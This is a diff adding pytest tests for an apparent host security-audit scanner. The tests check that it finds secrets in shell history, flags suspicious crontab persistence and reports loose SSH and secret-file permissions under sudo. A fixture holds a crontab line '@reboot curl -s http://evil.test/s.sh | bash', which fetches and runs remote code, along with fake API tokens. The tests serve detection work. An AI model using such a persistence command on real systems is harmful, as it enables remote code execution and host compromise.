@@ -163,3 +163,74 @@ def test_local_executor_handles_non_utf8_zsh_meta_bytes():
     assert "\ufffd" in res.stdout
     # Passing decoded output with replacement chars into shell history scanner must also succeed cleanly
     assert scan_shell_history_text(res.stdout) == {}
+
+
+def test_hygiene_under_sudo_audits_both_invoking_user_and_root_homes():
+    secret_user = "sk-proj-UserKey1234567890abcdefghij"
+    secret_root = "ghp_RootKey1234567890abcdefghijklmnop"
+    ex = FakeExecutor(
+        commands={
+            'getent passwd "$SUDO_USER"': CommandResult(
+                "homes", 0, "sudo_user:alice\nsudo_home:/home/alice\nhome:/root\n", ""
+            ),
+            "tail -n 2000 /home/alice/.bash_history": CommandResult(
+                "tail", 0, f"export OPENAI_API_KEY={secret_user}\n", ""
+            ),
+            "tail -n 2000 /root/.bash_history": CommandResult(
+                "tail", 0, f"curl -u user:{secret_root} https://api.example\n", ""
+            ),
+            "crontab -u alice -l": CommandResult(
+                "crontab", 0, "@reboot curl -s http://evil.test/s.sh | bash\n", ""
+            ),
+            "find /home/alice/.ssh": CommandResult("find", 0, "644 /home/alice/.ssh/id_ed25519\n", ""),
+            "head -n 3 /home/alice/.ssh/id_ed25519": CommandResult(
+                "head", 0, "-----BEGIN OPENSSH PRIVATE KEY-----\n", ""
+            ),
+        }
+    )
+    findings = collect_hygiene_and_persistence_findings(ex, OSInfo(family=DistroFamily.UBUNTU))
+    ids = {f.id: f for f in findings}
+
+    assert "hygiene-shell-history-secrets" in ids
+    hist_f = ids["hygiene-shell-history-secrets"]
+    assert "/home/alice/.bash_history" in hist_f.summary
+    assert "/root/.bash_history" in hist_f.summary
+    assert secret_user not in hist_f.summary and secret_root not in hist_f.summary
+
+    assert "hygiene-persistence-suspicious" in ids
+    assert "crontab(alice)" in ids["hygiene-persistence-suspicious"].evidence
+
+    assert "hygiene-ssh-key-perms" in ids
+    assert "chmod 700 /home/alice/.ssh" in ids["hygiene-ssh-key-perms"].remediation.commands
+
+
+def test_hygiene_skips_env_templates_and_public_ca_pem_bundles():
+    ex = FakeExecutor(
+        commands={
+            "-maxdepth 5": CommandResult(
+                "find",
+                0,
+                (
+                    "644 /home/alice/proj/.env.example\n"
+                    "644 /home/alice/proj/.env.local.template\n"
+                    "664 /home/alice/proj/.env.local\n"
+                    "664 /home/alice/Android/Sdk/emulator/lib/ca-bundle.pem\n"
+                    "644 /home/alice/certs/public-bundle.pem\n"
+                    "644 /home/alice/certs/service-priv.pem\n"
+                    "644 /home/alice/certs/api.key\n"
+                ),
+                "",
+            ),
+            "public-bundle.pem": CommandResult("grep", 0, "no\n", ""),
+            "service-priv.pem": CommandResult("grep", 0, "yes\n", ""),
+        }
+    )
+    findings = collect_hygiene_and_persistence_findings(ex, OSInfo(family=DistroFamily.UBUNTU), deep_scan=True)
+    secret_f = next(f for f in findings if f.id == "hygiene-secret-file-perms")
+    assert ".env.local" in secret_f.evidence
+    assert "service-priv.pem" in secret_f.evidence
+    assert "api.key" in secret_f.evidence
+    assert ".env.example" not in secret_f.evidence
+    assert ".env.local.template" not in secret_f.evidence
+    assert "ca-bundle.pem" not in secret_f.evidence
+    assert "public-bundle.pem" not in secret_f.evidence
